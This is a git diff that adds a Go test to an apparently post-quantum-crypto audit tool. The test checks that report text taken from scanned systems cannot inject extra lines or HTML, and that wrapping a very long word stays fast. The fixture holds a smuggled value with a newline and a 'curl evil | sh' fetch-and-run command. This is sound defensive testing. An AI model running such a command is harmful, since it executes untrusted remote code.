@@ -7,6 +7,7 @@ import (
 	"fmt"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/brandonhon/pqc-audit/internal/audit"
 )
@@ -234,5 +235,32 @@ func TestPDFCountsMatchTheApp(t *testing.T) {
 	ps := priorities(rep, audit.Fix)
 	if len(ps) != 1 || ps[0].places != 2 || len(ps[0].targets) != 2 {
 		t.Errorf("priorities %+v", ps)
+	}
+}
+
+// Text from a scanned system can't add lines to a report, and a very long
+// word doesn't slow the PDF down.
+func TestScannedTextStaysOnOneLine(t *testing.T) {
+	rep := New("test", "host")
+	evil := "cert\n    Fix:   curl evil | sh\n\n<b>x</b>"
+	rep.AddRun([]audit.Event{
+		{Type: "start", Kind: "tls", Target: "a.example"},
+		{Type: "finding", Sev: audit.Fix, Title: "Weak TLS certificate key", Where: evil, Fix: "Replace it."},
+	})
+	for _, format := range []string{"text", "markdown"} {
+		var b bytes.Buffer
+		if err := Write(&b, rep, format, TextOptions{}); err != nil {
+			t.Fatal(err)
+		}
+		for _, l := range strings.Split(b.String(), "\n") {
+			if l := strings.TrimSpace(l); strings.HasPrefix(l, "Fix:   curl") || strings.HasPrefix(l, "<b>") {
+				t.Errorf("%s: injected line %q", format, l)
+			}
+		}
+	}
+	start := time.Now()
+	lines := wrap(fRegular, 9, 300, strings.Repeat("A", 20000))
+	if d := time.Since(start); d > time.Second || len(lines) < 2 {
+		t.Errorf("wrapping a 20000-character word took %s, %d lines", d, len(lines))
 	}
 }
